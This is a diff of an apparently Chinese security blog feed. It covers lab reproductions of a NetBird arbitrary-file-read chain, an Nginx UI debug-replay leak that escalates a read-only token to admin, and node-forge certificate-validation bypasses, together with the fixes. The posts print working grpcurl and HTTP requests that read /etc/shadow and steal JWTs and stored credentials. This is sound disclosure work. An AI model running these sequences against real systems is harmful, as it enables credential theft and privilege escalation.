-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
-<p>第一条返回 {}，守护进程日志写的是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
-<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
-<p>第二步把 uploadURL 指到本机监听端口：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
-<p>返回：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
-<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
-<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
-<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
-<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
-<p>PR #6975 把这条链拆成三个点。</p>
-<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
-<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
-<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
-<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
-<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
-<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
-<ul>
-<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
-<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
-<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
-<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
-<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
-<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
-<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
-</ul>
-<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
-<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
-<ul>
-<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
-<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
-<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
-<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
-</ul>
-<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
-<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
-<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
-<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+<p>整个  <code>/debug</code>  分组还套了  <code>logger.SkipAuditMiddleware()</code> ， <code>router.go</code>  第 12 行的行内注释写的是 &quot;Skip audit logging for all debug routes&quot;。读回放这件事本身不会在审计里留下记录。</p>
+<p>2.5.3 的  <code>internal/middleware/middleware.go</code>  第 115 行是  <code>apiScopeForRequest</code> ：GET、HEAD、OPTIONS 一律按  <code>api:read</code>  校验，除非路径在  <code>serviceTokenWriteGETPaths</code>  里。那张表只有 6 条（ <code>/api/backup</code> 、 <code>/api/certs/:id/revoke</code> 、 <code>/api/domain/:name/cert</code> 、 <code>/api/geolite/download</code> 、 <code>/api/system/restart</code> 、 <code>/api/upgrade/perform</code> ），没有  <code>/api/debug</code>  的任何一条。</p>
+<p>debug 路由从 v2.2.0 起就挂在同一个路由组里，那时候只有登录用户自己的 JWT 能调；2.5.3 开始发只读 token，这条读回放的路才多了一个低权限入口。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577289340-30o2r-fig1_flow.png?v=1" alt="请求回放的来路和三条出口" /></p>
+<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
+<p>用官方 v2.5.3 linux-64 release 二进制，SQLite 库，监听 127.0.0.1:19000。配置里  <code>SkipInstallation = true</code> ，先用  <code>nginx-ui reset-password</code>  重置 admin 密码。登录接口收的是  <code>encrypted_params</code> ：先  <code>POST /api/crypto/public_key</code>  拿 RSA 公钥，把  <code>&#123;&quot;name&quot;:&quot;admin&quot;,&quot;password&quot;:&quot;...&quot;&#125;</code>  用 PKCS1v15 加密再 base64，POST 到  <code>/api/login</code> ，返回的  <code>token</code>  就是管理员 JWT。</p>
+<p>登录后建一个只读 token（这一步用管理员 JWT，模拟管理员给自动化脚本发 token）：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...s...</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;2fmZLtOVrR3ZN_i8&quot;,&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:28:52.115782751+08:00&quot;,&quot;token&quot;:&quot;nui_pat_2fmZLt...EIWU&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>（以上 token 值都来自本地靶场实例，下同。）</p>
+<p>换成只读 token 列回放：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer nui_pat_2fmZLt...EIWU</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;data&quot;:[&#123;&quot;request_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;correlation_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;ip&quot;:&quot;127.0.0.1&quot;,&quot;req_url&quot;:&quot;/api/service_tokens&quot;,&quot;req_method&quot;:&quot;POST&quot;,&quot;resp_status_code&quot;:&quot;201&quot;,&quot;start_time&quot;:1798576142,&quot;status&quot;:&quot;Completed&quot;,&quot;user_agent&quot;:&quot;python-requests/2.32.3&quot;,&quot;latency&quot;:&quot;7.385964ms&quot;&#125;],&quot;total&quot;:32&#125;</span><br></pre></td></tr></table></figure>
+<p>（ <code>data</code>  里是 20 条摘要，上面只留了第一条。）</p>
+<p>拿列表里的 request_id 取详情， <code>GET /api/debug/request/7cca294d-19b3-4528-90c2-18560c073d53</code>  返回的是整条 trace，对应一次新建用户的请求：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;request_id&quot;</span>: <span class="string">&quot;7cca294d-19b3-4528-90c2-18560c073d53&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_url&quot;</span>: <span class="string">&quot;/api/users&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_method&quot;</span>: <span class="string">&quot;POST&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_header&quot;</span>: <span class="string">&quot;&#123;\&quot;Accept\&quot;:[\&quot;*/*\&quot;],\&quot;Authorization\&quot;:[\&quot;[REDACTED]\&quot;],\&quot;Content-Type\&quot;:[\&quot;application/json\&quot;],\&quot;Cookie\&quot;:[\&quot;_nginx_ui_secure_session=0024ab45...\&quot;],\&quot;User-Agent\&quot;:[\&quot;python-requests/2.32.3\&quot;]&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_body&quot;</span>: <span class="string">&quot;&#123;\&quot;name\&quot;: \&quot;traceuser1\&quot;, \&quot;password\&quot;: \&quot;TrAcE#Passw0rd\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_status_code&quot;</span>: <span class="string">&quot;200&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_body&quot;</span>: <span class="string">&quot;&#123;\&quot;id\&quot;:3,\&quot;created_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;updated_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;name\&quot;:\&quot;traceuser1\&quot;,\&quot;status\&quot;:true,\&quot;enabled_2fa\&quot;:false,\&quot;language\&quot;:\&quot;en\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;session_logs&quot;</span>: <span class="string">&quot;[&#123;\&quot;time\&quot;:1798576147,\&quot;level\&quot;:\&quot;error\&quot;,\&quot;caller\&quot;:\&quot;github.com/uozi-tech/cosy@v1.34.1/valid/db_unique.go:44\&quot;,\&quot;message\&quot;:\&quot;[2.449ms] [rows:0] record not found SELECT id, name, name FROM `users` WHERE `name` = \\\&quot;traceuser1\\\&quot; ...\&quot;&#125;]&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>Authorization</code>  头被换成了  <code>[REDACTED]</code> ，这是 2.5.3 脱敏逻辑做的； <code>req_body</code>  里的密码没有被动过。</p>
+<p>DNS 凭据同理。往  <code>/api/dns_credentials</code>  POST 一条 Cloudflare 配置之后，对应 trace 的  <code>req_body</code>  原样留着：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>: <span class="string">&quot;repro-dns&quot;</span>, <span class="attr">&quot;provider&quot;</span>: <span class="string">&quot;Cloudflare&quot;</span>, <span class="attr">&quot;provider_code&quot;</span>: <span class="string">&quot;cloudflare&quot;</span>, <span class="attr">&quot;configuration&quot;</span>: &#123;<span class="attr">&quot;credentials&quot;</span>: &#123;<span class="attr">&quot;api_token&quot;</span>: <span class="string">&quot;CF-REP-TOKEN-9f8e7d6c5b4a&quot;</span>&#125;, <span class="attr">&quot;additional&quot;</span>: &#123;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="apilogin-的响应体里有管理员-jwt"><a class="anchor" href="#apilogin-的响应体里有管理员-jwt">#</a> /api/login 的响应体里有管理员 JWT</h2>
+<p>回放列表里还有一条  <code>POST /api/login</code> 。它的  <code>req_body</code>  是加密后的  <code>encrypted_params</code> ，翻不出东西；但  <code>resp_body</code>  是登录接口的完整响应：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;ok&quot;</span>,<span class="attr">&quot;code&quot;</span>:<span class="number">200</span>,<span class="attr">&quot;token&quot;</span>:<span class="string">&quot;eyJhbG...WhYM&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<p>这是  <code>internal/user/user.go</code>  第 210 行  <code>generateJWT</code>  签出来的登录 token， <code>ExpiredTime</code>  是 24 小时（同文件第 17 行）。把它塞进 Authorization 头，就能以管理员身份调接口：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...WhYM</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;JdRMOLWY4N3RqPny&quot;,&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:26:04.16208681+08:00&quot;,&quot;token&quot;:&quot;nui_pat_JdRMOL...WIU&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>这里不能用只读 token 直接调  <code>/api/service_tokens</code> ，它在  <code>serviceTokenInteractivePaths</code>  表里，只允许登录用户；但回放里那条 login trace 给的正是一个登录用户 token。</p>
+<p>为什么 login 没被脱敏？2.5.3 的  <code>api/audit/middleware.go</code>  第 49 到 78 行的  <code>sanitizeAuditLog</code>  只做三件事：把  <code>Authorization</code>  和  <code>X-Node-Secret</code>  两个 header 换成  <code>[REDACTED]</code> ；把 URL 里的  <code>node_secret</code>  query 换掉；handler 显式调过  <code>MarkSensitiveRequest</code>  或  <code>MarkSensitiveResponse</code>  的，把 body 换成一句占位符。整棵源码树里调过这两个函数的只有  <code>api/cluster/node.go</code> （97、148、274 行）、 <code>api/cluster/node_auth.go</code> （65 行）和  <code>mcp/service_tokens.go</code> （78、92 行），登录路径不在其中。</p>
+<p>回放是全局的： <code>MonitorHub</code>  只有一个实例，谁的请求都进同一个环形缓冲。只读 token 不需要知道管理员什么时候登录，翻一遍历史就能找到那条 login 记录。顺带一提， <code>req_header</code>  里的  <code>Cookie</code>  也没有脱敏， <code>_nginx_ui_secure_session</code>  的值原样躺在里面；这个 cookie 是短 token 接口的会话绑定，单独用处不大，但它说明白名单式的脱敏漏了哪些头。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577312453-4s6kl-fig2_chain.png?v=1" alt="从只读 token 到管理员的三段数据" /></p>
+<h2 id="300-的改法"><a class="anchor" href="#300-的改法">#</a> 3.0.0 的改法</h2>
+<p>修复在 3.0.0，两个提交都在 2026 年 11 月 5 日，对应 GHSA-r7jh-phfh-fm3q（CVE-2026-161188）。</p>
+<p><code>d29d549d04</code>  把 debug 包从 router 里摘掉， <code>router/routers.go</code>  第 122 到 125 行留了一段注释，说 cosy 的 debug monitor 故意不再 import 或挂载，因为前端从来不用它。同一次提交新增  <code>api/audit/sensitive.go</code> ，里面是一张按「方法 + gin 路由模板」索引的表，75 条（ <code>POST /api/users</code> 、 <code>POST /api/dns_credentials</code> 、 <code>POST /api/settings</code> 、证书、通知、备份、集群节点、插件设置等），每条标注脱敏 request 还是 response；表外还有按字段名判断的规则， <code>password</code> 、 <code>secret</code> 、 <code>token</code> 、 <code>apikey</code> 、 <code>privatekey</code>  这些词整词出现就换成  <code>[REDACTED]</code> 。 <code>sanitizeAuditLog</code>  改成按名字处理 header 和 query， <code>session_logs</code>  跟着一起换掉。</p>
+<p>脱敏是不是真的执行，还要看有没有人读这份审计。 <code>api/audit/middleware.go</code>  第 115 行的  <code>auditSinkConfigured</code>  判断  <code>logger.GetMonitorReporter() != nil || SLSSettings.Enable()</code> ，第 119 行的  <code>hasAuditSink</code>  用它；没有 sink 的时候，快照和脱敏一起跳过（第 207 行直接 return）。3.0.0 摘掉 debug 包之后，默认配置下 reporter 是 nil、SLS 也没开，脱敏代码在那套环境里不跑；而在 2.5.3 里，那个 reporter 正是 cosy/debug 的  <code>init()</code>  注册的，sink 本身就是那份请求回放。所以想在 3.0.0 上看到脱敏后的审计条目，得先配一个 sink（比如把 SLS 打开）。</p>
+<p>那张 75 条的路由表是人工维护的。 <code>router/audit_sensitive_routes_test.go</code>  只断言表里每一条路由都还能在注册表里找到（路由改名不会悄悄掉出脱敏），不会反过来检查所有带凭据的路由都在表里；新加的路由不在表里，就只能指望字段名规则兜底。</p>
+<p><code>e9c97f2e47</code>  补的是并发下的问题。cosy 的审计 goroutine 在 handler 返回之后才跑，这时 gin 已经把 context 交给下一个请求了；原来的 sanitizer 从活着的 context 里读路由、URL、header 和标记位，高并发时 A 请求的 body 可能套着 B 请求的规则，把本该脱敏的凭据留下来。现在 handler 结束时先拷一份快照（路由模板、URL、header、敏感标记、用户），按 request_id 交给 goroutine。</p>
+<p>在 3.0.0 上把同样的步骤走一遍， <code>/api/debug/requests</code>  直接 404：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19001</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer ***</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">404</span> Not Found</span><br><span class="line">&#123;&quot;message&quot;:&quot;not found&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>这个修复没有回补到 2.x 分支： <code>git tag --contains d29d549d04</code>  从 v3.0.0 开始。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577318207-5nx24-fig3_compare.png?v=1" alt="2.5.3 与 3.0.0 的差别" /></p>
+<h2 id="升级前先做的两件事"><a class="anchor" href="#升级前先做的两件事">#</a> 升级前先做的两件事</h2>
+<p>能升 3.0.0 就升。升不了就在反向代理层把  <code>/api/debug</code>  整个 deny 掉，并把所有  <code>api:read</code>  token 收回；这个版本里「读回放」和「看审计」是同一份权限，只读 token 的信任边界就是整个实例的凭据。</p>
+<p>升完还要轮换：只读 token 存在期间，管理员提交过的用户密码、DNS 凭据、S3 key、通知 token 都应当成已经泄露，因为那份回放不只在内存里，配了 SLS 的话，审计日志里也有一份同样的 body。</p>
 ]]></content>
       <categories>
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>漏洞复现</tag>
-        <tag>NetBird</tag>
-        <tag>Linux</tag>
+        <tag>CVE-2026-161188</tag>
+        <tag>Nginx UI</tag>
+        <tag>cosy</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>给证书 PEM 加一个错位的等号，node-forge 1.4.5 仍把它当作 CA</title>
+    <url>/2026/12/29/node-forge-161164-misplaced-base64-equals-ca-true/</url>
+    <content><![CDATA[<h2 id="一条本地链四个版本"><a class="anchor" href="#一条本地链四个版本">#</a> 一条本地链，四个版本</h2>
+<p>node-forge 的  <code>pki.verifyCertificateChain()</code>  从 1.4.3 开始才检查 X.509 的 nameConstraints。之后 1.4.5、1.4.6、1.5.0 接连发版，修了一批能绕过这套检查的边角。这次把其中能独立复现的五条拿出来，用同一套自己生成的 root → 受限中间 CA → leaf 链，在四个版本上各跑一遍，看每一版到底把哪个口子关上了。</p>
+<a id="more"></a>
+<p>五条分别是：废弃的  <code>subjectAltName</code>  OID  <code>2.5.29.7</code>  没被算进约束（CVE-2026-161318）、信任锚的约束在末证 self-issued 时被跳过（CVE-2026-161319）、同一张证书里写两遍  <code>basicConstraints</code>  只认第一份（CVE-2026-161320）、base64 里一个错位的等号能让证书内容悄悄变样（CVE-2026-161164）、 <code>forge.http</code>  的默认主机名检查只看 CN（CVE-2026-159117）。前四条 1.4.5 和 1.4.6 修完，CN 那条要等到 1.5.0。</p>
+<p>证书和私钥都在本地生成（四组 2048 位 RSA）。除了直接调  <code>verifyCertificateChain()</code> ，还用  <code>forge.tls</code>  起了一个内存里的 mock 服务端，把 leaf 和中间证书塞进 TLS 的 Certificate 消息，让客户端用默认 verify、caStore 里只放 root 跑完整握手，确认这些结论在 TLS 路径上一样成立。构造受限中间 CA 的代码大致是这样：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// nameConstraints 里带 permitted dNSName .example.com</span></span><br><span class="line"><span class="keyword">const</span> inter = mkCert(&#123;</span><br><span class="line">  subject: dn(<span class="string">&#x27;Constrained CA&#x27;</span>),</span><br><span class="line">  issuer: dn(<span class="string">&#x27;Test Root&#x27;</span>),</span><br><span class="line">  pubKey: pub(<span class="string">&#x27;inter&#x27;</span>), <span class="attr">signKey</span>: priv(<span class="string">&#x27;root&#x27;</span>),</span><br><span class="line">  exts: [</span><br><span class="line">    &#123;<span class="attr">name</span>: <span class="string">&#x27;basicConstraints&#x27;</span>, <span class="attr">cA</span>: <span class="literal">true</span>, <span class="attr">critical</span>: <span class="literal">true</span>&#125;,</span><br><span class="line">    &#123;<span class="attr">name</span>: <span class="string">&#x27;keyUsage&#x27;</span>, <span class="attr">keyCertSign</span>: <span class="literal">true</span>, <span class="attr">critical</span>: <span class="literal">true</span>&#125;,</span><br><span class="line">    &#123;<span class="attr">id</span>: <span class="string">&#x27;2.5.29.30&#x27;</span>, <span class="attr">critical</span>: <span class="literal">true</span>, <span class="attr">value</span>: ncDER([&#123;<span class="attr">type</span>: <span class="number">2</span>, <span class="attr">value</span>: <span class="string">&#x27;.example.com&#x27;</span>&#125;])&#125;,</span><br><span class="line">  ],</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
+<h2 id="废弃的-oid-也会被当成-subjectaltname"><a class="anchor" href="#废弃的-oid-也会被当成-subjectaltname">#</a> 废弃的 OID 也会被当成 subjectAltName</h2>
+<p>leaf 上先放一个 id 为  <code>2.5.29.7</code> （废弃的 subjectAltName OID）的扩展，内容是  <code>evil.com</code> ，再放标准的  <code>2.5.29.17</code> ，内容是  <code>www.example.com</code> 。中间 CA 的 permitted 子树是  <code>.example.com</code> 。</p>
+<p>1.4.3 和 1.4.4 校验时只拿  <code>2.5.29.17</code>  里的名字去比约束， <code>www.example.com</code>  落在 permitted 里，链通过；可应用里用  <code>cert.getExtension('subjectAltName')</code>  取名字，拿到的却是排在前面的 2.5.29.7，读出来是  <code>evil.com</code> 。到 1.4.5，2.5.29.7 里的名字也一起送去比约束，同一条链直接报  <code>Certificate subject name is not permitted by a name constraint.</code> 。1.4.6 还改了  <code>getExtension()</code> ：按名字先找现行 OID，找不到才退回废弃那份，同样这步调用返回的变成了  <code>www.example.com</code> 。</p>
+<h2 id="末证跟锚同名锚的约束就没有生效"><a class="anchor" href="#末证跟锚同名锚的约束就没有生效">#</a> 末证跟锚同名，锚的约束就没有生效</h2>
+<p>签一张跟信任锚同 DN（ <code>Anchor R</code> ）的新证书 R2，公钥换成另一把，用它签 subject 为  <code>evil.com</code>  的 leaf。caStore 里放的是带  <code>.example.com</code>  permitted 约束的锚。</p>
+<p>1.4.3 和 1.4.4 把  <code>[leaf, R2]</code>  判为合法：锚的约束原本只在链上最后一张证书不是 self-issued 时才收集，R2 的 subject 和 issuer 同名（都是  <code>Anchor R</code> ），被当成锚自己而跳过了约束检查，验证循环又按名字在 store 里找到了锚并验了 R2 的签名。同一条链在末尾再显式补上锚本身（ <code>[leaf, R2, anchor]</code> ）时，1.4.3 反而会拒绝，说明前一跳是绕过去的。1.4.5 改成对每个末证都按 DER 找一次对应的锚，只要不是锚自身就套用它的约束，这条链开始报  <code>not permitted by a name constraint</code> 。</p>
+<h2 id="同一个扩展写两遍"><a class="anchor" href="#同一个扩展写两遍">#</a> 同一个扩展写两遍</h2>
+<p>中间证书写两份  <code>basicConstraints</code> ：第一份  <code>cA: true</code>  加  <code>keyUsage: keyCertSign</code> ，第二份  <code>cA: false</code>  加  <code>digitalSignature</code> 。1.4.3 和 1.4.4 只用第一份（ <code>getExtension()</code>  返回第一个匹配项），顺手把它当 CA 签的 leaf 也验过了。1.4.5 起  <code>verifyCertificateChain()</code>  会先查整条链上有没有重复 OID 的扩展，有就直接报  <code>Certificate has a duplicate extension.</code> 。</p>
+<h2 id="一个错位的等号cve-2026-161164"><a class="anchor" href="#一个错位的等号cve-2026-161164">#</a> 一个错位的等号（CVE-2026-161164）</h2>
+<p>上面四条都还要 CA 签一张长成那样的证书，这条不用任何密钥：只改证书 PEM 里 base64 的一个字符， <code>cA=false</code>  就会被读成  <code>cA=true</code> ，签名还验得过。</p>
+<p>问题在  <code>util.decode64()</code> 。它把输入按 4 个字符一组：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line">enc1 = _base64Idx[input.charCodeAt(i++) - <span class="number">43</span>];</span><br><span class="line">enc2 = _base64Idx[input.charCodeAt(i++) - <span class="number">43</span>];</span><br><span class="line">enc3 = _base64Idx[input.charCodeAt(i++) - <span class="number">43</span>];</span><br><span class="line">enc4 = _base64Idx[input.charCodeAt(i++) - <span class="number">43</span>];</span><br><span class="line"></span><br><span class="line">output += <span class="built_in">String</span>.fromCharCode((enc1 &lt;&lt; <span class="number">2</span>) | (enc2 &gt;&gt; <span class="number">4</span>));</span><br><span class="line"><span class="keyword">if</span> (enc3 !== <span class="number">64</span>) &#123;</span><br><span class="line">  output += <span class="built_in">String</span>.fromCharCode(((enc2 &amp; <span class="number">15</span>) &lt;&lt; <span 